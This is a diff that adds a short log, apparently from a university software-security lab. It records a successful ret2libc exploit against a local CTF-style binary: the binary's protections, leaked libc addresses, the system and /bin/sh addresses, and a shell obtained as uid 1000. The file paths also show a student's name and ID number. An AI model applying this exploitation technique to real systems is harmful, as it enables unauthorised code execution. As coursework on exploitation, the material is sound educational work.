@@ -1,0 +1,10 @@
+[*] 目标 attachments/ret2libc3
+[*] 防护 arch=i386 NX=on PIE=False Canary=False RELRO=Partial
+[*] 运行时 libc：/lib/i386-linux-gnu/libc.so.6
+[*] puts@plt = 0x8048460，main = 0x8048618，__libc_start_main@got = 0x804a024
+[x] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc3'
+[+] Starting local process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc3': pid 480
+[*] 泄露 __libc_start_main = 0xf7d0dcf0 -> libc 基址 = 0xf7ce9000
+[*] system = 0xf7d39420，/bin/sh = 0xf7eacde8
+[*] Stopped process '/mnt/e/文档/作业/软件与系统安全2026秋/实验2/楼云韬_202628013229010_EX2A/楼云韬_202628013229010_ex2A_src/attachments/ret2libc3' (pid 480)
+[+] ret2libc3 利用成功，shell 中 id -un = venus，uid = 1000
